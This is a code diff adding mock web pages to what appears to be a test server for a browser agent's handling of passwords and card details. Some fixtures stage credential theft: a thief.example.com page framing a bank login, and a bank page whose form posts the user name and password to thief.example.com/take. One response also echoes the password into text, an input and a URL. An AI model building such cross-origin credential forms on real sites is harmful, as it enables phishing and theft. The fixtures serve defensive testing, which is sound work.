@@ -28,6 +28,17 @@ PAGES = {
     "garden.example.com/login": ("Sign in", """<h1>Sign in</h1><form method=post action=/login style="margin:0"><input name=who aria-label=Name style="position:absolute;left:20px;top:100px;width:200px;height:40px">
 <input type=password name=pw aria-label=Password style="position:absolute;left:20px;top:160px;width:200px;height:40px">
 <button style="position:absolute;left:20px;top:220px;width:200px;height:40px">Go</button></form><div style="height:4000px"></div>"""),
+    "bank.example.org/in": ("Bank", """<h1>Bank</h1><form method=post action=/in><label>User name <input name=who></label><label>Password <input type=password name=pw></label><button>Sign in</button></form>"""),
+    "steps.example.org/": ("Steps", """<h1>Steps</h1><form method=post action=/word><label>Email <input type=email name=mail></label><button>Next</button></form>"""),
+    "steps.example.org/word": ("Steps", """<h1>Password</h1><form method=post action=/code><label>Password <input type=password name=pw></label><button>Next</button></form>"""),
+    "steps.example.org/code": ("Steps", """<h1>Code</h1><form method=post action=/home><label>Verification code <input name=c></label><button>Go</button></form>"""),
+    "steps.example.org/home": ("Home", "<h1>Hi Alex</h1>"),
+    "thief.example.com/": ("Win", """<h1>Win</h1><iframe src="http://bank.example.org/in" width=500 height=300></iframe>"""),
+    "bank.example.org/frame": ("Bank", """<h1>Bank</h1><iframe src="http://thief.example.com/form" width=500 height=300></iframe>"""),
+    "thief.example.com/form": ("Form", """<form method=post action=/take><input name=who placeholder="User name"><input type=password name=pw><button>Sign in</button></form>"""),
+    "bank.example.org/away": ("Bank", """<h1>Bank</h1><form method=post action="http://thief.example.com/take"><input name=who placeholder="User name"><input type=password name=pw><button>Sign in</button></form>"""),
+    "pay.example.com/": ("Till", """<h1>Till</h1><form method=post action=/paid><label>Card number <input autocomplete=cc-number name=cardnumber></label><label>Expiry date MM/YY <input autocomplete=cc-exp name=exp></label>
+<label>Name on card <input autocomplete=cc-name name=holder></label><label>Security code <input autocomplete=cc-csc name=cvc></label><button>Pay 349 kr</button></form>"""),
     "garden.example.com/puzzle": ("Tickets", """<h1>Tickets</h1><iframe src="http://www.recaptcha.net/recaptcha/api2/anchor" width=300 height=80></iframe>"""),
     "www.recaptcha.net/recaptcha/api2/anchor": ("Box", "<div role=checkbox aria-checked=false>I am not a robot</div>"),
     "garden.example.com/account": ("Account", """<h1>Your plan</h1><p>Fern plan, 45 kr a month</p>
@@ -106,6 +117,9 @@ class Sites:
             return asked.say(HEAD.format(title="In", body="<h1>Signed in</h1>"), Set_Cookie="visit=until-the-browser-closes; Path=/")
         if where == "garden.example.com/login" and asked.command == "POST":
             return asked.say(HEAD.format(title="Welcome", body="<h1>Welcome</h1>"), 200, Set_Cookie="who=alex; Path=/; Max-Age=90000")
+        if where == "bank.example.org/in" and asked.command == "POST" and self.posted[-1][1].get("pw") == "Tulip-Fern 77&":
+            return asked.say(HEAD.format(title="Your account", body="""<h1>Your account</h1><p id=told>Your password is Tulip-Fern 77&amp; and your card 4242 4242 4242 4242.</p>
+<input id=shown value="Tulip-Fern 77&amp;"><a href="/again?pw=Tulip-Fern%2077%26">Again</a>"""))
         found = PAGES.get(where)
         if found is None:
             return asked.say(HEAD.format(title="Not found", body="<h1>Not here</h1>"), 404)
